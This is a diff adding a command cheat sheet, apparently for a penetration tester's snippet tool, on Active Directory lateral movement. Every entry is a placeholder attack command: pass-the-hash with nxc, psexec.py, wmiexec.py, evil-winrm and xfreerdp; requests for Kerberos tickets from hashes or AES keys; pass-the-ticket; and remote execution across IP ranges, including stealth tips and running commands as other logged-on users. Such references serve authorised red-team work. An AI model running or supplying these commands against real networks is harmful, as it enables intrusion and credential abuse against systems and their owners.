@@ -1,0 +1,78 @@
+% ad, lateral-movement, pth, ptt
+@ vars-common
+
+; Source: Orange Cyberdefense AD mindmap (lateral movement / Admin access).
+
+$ ccache: fdfind -t f -e ccache . 2>/dev/null
+
+; ---- Pass-the-Hash (NT hash instead of password) ----
+
+# check admin access across a range with a hash
+nxc smb <ip_range> -u '<user>' -H '<hash>'
+
+# psexec with a hash (SYSTEM shell, noisy: drops a service)
+psexec.py -hashes ':<hash>' '<domain>/<user>@<ip>'
+# wmiexec with a hash (semi-interactive, stealthier)
+wmiexec.py -hashes ':<hash>' '<domain>/<user>@<ip>'
+
+# WinRM with a hash
+evil-winrm -i <ip> -u '<user>' -H '<hash>'
+
+# RDP with a hash (restricted admin must be enabled)
+xfreerdp /u:<user> /d:<domain> /pth:<hash> /v:<ip>
+
+# xfreerdp: usable session (clipboard, drive share, ignore cert, dynres)
+xfreerdp /u:<user> /d:<domain> /p:'<password>' /v:<ip> /cert:ignore +clipboard /drive:share,. /dynamic-resolution
+
+; ---- Overpass-the-Hash (hash/key -> TGT) ----
+
+# request a TGT from an NT hash
+getTGT.py '<domain>/<user>' -hashes ':<hash>' -dc-ip <dc_ip>
+
+# request a TGT from an AES key
+getTGT.py '<domain>/<user>' -aesKey <aes_key> -dc-ip <dc_ip>
+
+; ---- Pass-the-Ticket ----
+
+# point impacket at a ccache
+export KRB5CCNAME=<ccache>
+
+# then authenticate with -k -no-pass (use the host FQDN)
+psexec.py -k -no-pass '<domain>/<user>@<target_fqdn>'
+
+# check the ticket
+klist
+
+; ---- Execution methods (pick per environment) ----
+
+# psexec: SYSTEM, creates a service (noisy)
+psexec.py '<domain>/<user>:<password>@<ip>'
+
+# wmiexec: semi-interactive, runs as the user (quieter)
+wmiexec.py '<domain>/<user>:<password>@<ip>'
+
+# atexec: one command via scheduled task
+atexec.py '<domain>/<user>:<password>@<ip>' '<command>'
+
+# smbexec: service-based, no output file on disk
+smbexec.py '<domain>/<user>:<password>@<ip>'
+
+# wmiexec/psexec: run as a specific target, custom share, single command
+wmiexec.py '<domain>/<user>:<password>@<ip>' '<command>'
+
+# wmiexec: quieter via -silentcommand, choose output share
+wmiexec.py -silentcommand -share C$ '<domain>/<user>:<password>@<ip>'
+
+# nxc: run a command on a whole range at once
+nxc smb <ip_range> -u '<user>' -p '<password>' -x '<command>'
+
+# nxc: pick the exec backend (wmiexec/atexec/smbexec), run PowerShell
+nxc smb <ip> -u '<user>' -p '<password>' --exec-method wmiexec -X '<ps_command>'
+
+# nxc: only show hosts where this account is local admin (Pwn3d!)
+nxc smb <ip_range> -u '<user>' -p '<password>' -d <domain>
+
+; ---- Token / session impersonation (nxc, needs admin) ----
+
+# run a command as a logged-on user via scheduled task
+nxc smb <ip> -u '<user>' -p '<password>' -M schtask_as -o USER='<logged_on_user>' CMD='<command>'
